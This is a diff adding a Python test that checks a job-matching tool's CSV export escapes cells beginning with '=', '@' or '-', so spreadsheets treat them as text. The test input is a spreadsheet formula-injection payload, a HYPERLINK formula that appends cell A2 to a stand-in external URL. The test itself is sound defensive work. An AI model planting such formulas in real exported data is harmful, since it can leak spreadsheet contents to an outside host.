@@ -648,3 +648,17 @@ def test_every_authorization_pattern_has_its_gate_words():
     for flag, patterns in sdr.AUTHORIZATION_CHECKS.items():
         assert len(sdr.AUTHORIZATION_GATES[flag]) == len(patterns), flag
         assert all(words for words in sdr.AUTHORIZATION_GATES[flag]), flag
+
+
+def test_report_csv_writes_formula_cells_as_text(tmp_path):
+    # Board text such as a title starting with "=" must open as text, not run
+    # as a formula, in whatever spreadsheet the CSV is opened with.
+    import csv
+    path = tmp_path / "matches.csv"
+    sdr.write_csv(path, [{"title": '=HYPERLINK("https://x.example/?"&A2,"Apply")',
+                          "company": "@Acme", "location": "-Remote", "score": 97}],
+                  ["title", "company", "location", "score"])
+    with open(path, encoding="utf-8-sig", newline="") as fh:
+        (row,) = list(csv.DictReader(fh))
+    assert row == {"title": '\'=HYPERLINK("https://x.example/?"&A2,"Apply")',
+                   "company": "'@Acme", "location": "'-Remote", "score": "97"}
